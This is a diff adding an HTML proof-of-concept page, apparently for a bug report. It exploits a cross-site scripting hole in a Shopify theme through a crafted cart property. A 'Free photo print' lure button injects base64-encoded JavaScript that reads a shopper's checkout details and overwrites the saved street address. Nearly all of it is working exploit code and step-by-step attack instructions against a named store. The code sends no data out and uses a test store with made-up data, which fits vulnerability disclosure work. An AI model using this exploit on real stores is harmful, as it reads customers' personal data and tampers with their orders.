@@ -1,0 +1,85 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Free photo print</title>
+<link rel="icon" href="data:,">
+<h2>Free photo print with your order</h2>
+<p><a class="attack" target="_blank" style="display:inline-block;padding:16px 28px;background:#0a7d32;color:#fff;font:bold 22px sans-serif;text-decoration:none;border-radius:8px">Add the free photo to my cart</a></p>
+<hr>
+<p>Everything above is the attacker's page. Everything below is for the tester. All links open in a new tab, so keep this one.</p>
+<h3>Setup, as the shopper</h3>
+<ol>
+  <li><a href="https://xenoids-store.myshopify.com/" target="_blank">Open the store</a> and enter the store password.
+      It is only there because this is a development store.</li>
+  <li><a href="https://xenoids-store.myshopify.com/cart/add?id=44659602161725&amp;quantity=1&amp;return_to=/cart" target="_blank">Put a normal item in the cart</a>
+      and click <b>Check out</b>.</li>
+  <li>Fill in the made-up shopper. No card, no order. Then click an empty part of the page and wait 5 seconds.
+<pre>
+Email       rosa.quill@example.org
+Country     United States
+First name  Rosa
+Last name   Quill
+Address     4 Placebo Lane
+City        Portland
+State       Oregon
+ZIP code    97205
+Phone       5035550187
+</pre></li>
+  <li>Reload the checkout page. Every field must still be filled in, <b>the email too</b>.
+      If one is empty, fill it in again and reload again.</li>
+</ol>
+<h3>Attack</h3>
+<ol start="5">
+  <li>Click the green button at the top of this page, or <a class="attack" target="_blank">this link, which is the same</a>. The cart opens with <b>photo.jpg</b> on the first line.</li>
+  <li>In the cart, click the <b>up arrow</b> in the quantity box of that first line, once.</li>
+  <li>First dialog: the store's address and everything the shopper typed. Click OK and leave the tab alone.</li>
+  <li>Second dialog, about 15 seconds later: the street saved in the checkout is now <b>99 Attacker Road</b>.</li>
+  <li><a href="https://xenoids-store.myshopify.com/checkout" target="_blank">Open the checkout again</a>. The shopper's own page shows the new street.</li>
+</ol>
+<script>
+// This function is the code that runs on the store. It shows what it reads in a dialog and sends nothing anywhere.
+// 1. It opens /checkout in a frame. That is the same origin, so it can read the fields. The frame is visible on
+//    purpose; a real attacker would hide it.
+// 2. It fills in a new street the way a password manager does, and Shopify saves it.
+// 3. It opens a fresh copy of the checkout to see what was really saved.
+const payload = async () => {
+  const wait = ms => new Promise(done => setTimeout(done, ms));
+  let frame;
+  const field = name => frame.contentDocument?.querySelector('[name=' + name + ']');
+  const openCheckout = async () => {
+    frame?.remove();
+    frame = document.createElement('iframe');
+    frame.style = 'position:fixed;right:0;bottom:0;width:420px;height:420px;z-index:9999;background:#fff';
+    frame.src = '/checkout';
+    document.body.append(frame);
+    for (let i = 0; i < 120 && !(field('address1') && frame.contentDocument.readyState === 'complete'); i++) await wait(500);
+  };
+  try {
+    await openCheckout();
+    const names = ['email', 'firstName', 'lastName', 'address1', 'city', 'postalCode', 'phone'];
+    alert('Code running on ' + document.domain + '\n\n' + names.map(name => name + ': ' + (field(name).value || '(empty)')).join('\n'));
+    let saved;
+    for (let i = 0; i < 3 && saved !== '99 Attacker Road'; i++) {
+      await wait(3000);
+      const street = field('address1');
+      street.scrollIntoView({ block: 'center' });
+      street.value = '99 Attacker Road';
+      street.dispatchEvent(new Event('input', { bubbles: true }));
+      await wait(5000);
+      await openCheckout();
+      saved = field('address1').value;
+    }
+    alert('Street now saved in the checkout: ' + saved);
+  } catch (e) {
+    alert('The script stopped: ' + e);
+  }
+};
+
+// The bug: Debut prints a cart property without encoding when the property NAME contains "/uploads/".
+// The value ends in /uploads/photo.jpg, so the cart first shows only "photo.jpg".
+const code = btoa('(' + String(payload).replace(/\n\s+/g, '\n') + ')()');
+const value = `"><img src=x onerror="eval(atob('${code}'))">/uploads/photo.jpg`;
+const link = 'https://xenoids-store.myshopify.com/cart/add?id=44659602161725&quantity=1'
+  + '&properties%5BPhoto%20/uploads/%5D=' + encodeURIComponent(value) + '&return_to=/cart';
+for (const a of document.querySelectorAll('.attack')) a.href = link;
+</script>
